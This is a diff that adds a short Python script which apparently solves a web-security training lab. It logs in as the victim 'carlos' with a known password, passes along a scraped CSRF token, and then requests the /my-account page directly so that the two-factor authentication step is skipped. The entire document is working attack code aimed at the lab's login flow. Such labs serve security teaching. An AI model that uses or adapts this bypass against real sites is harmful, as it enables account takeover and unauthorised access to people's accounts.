@@ -1,0 +1,31 @@
+import re
+import requests
+
+session = requests.session()
+base_url = input("Enter the lab URL: ").strip().rstrip("/")
+login_url = f"{base_url}/login"
+
+
+def get_csrf(html):
+    match = re.search(r'name="csrf"[^>]*value="([^"]+)"', html) or \
+            re.search(r'value="([^"]+)"[^>]*name="csrf"', html)
+    return match.group(1) if match else None
+
+
+
+page = session.get(login_url, timeout=10)
+payload_data = {'username': 'carlos', 'password': 'montoya'}
+token = get_csrf(page.text)
+if token:
+    payload_data['csrf'] = token
+session.post(login_url, data=payload_data, timeout=10)
+print("[*] Sent the victim's username and password.")
+
+account = session.get(f"{base_url}/my-account", timeout=10)
+print(f"[*] Account page status: {account.status_code}, final URL: {account.url}")
+
+if "carlos" in account.text:
+    print("[*] Carlos's account page loaded. Check the lab banner to confirm it is solved.")
+else:
+    print("[*] Carlos's account page did not load. The 2FA check may not have been skipped.")
+    print(account.text[:300])
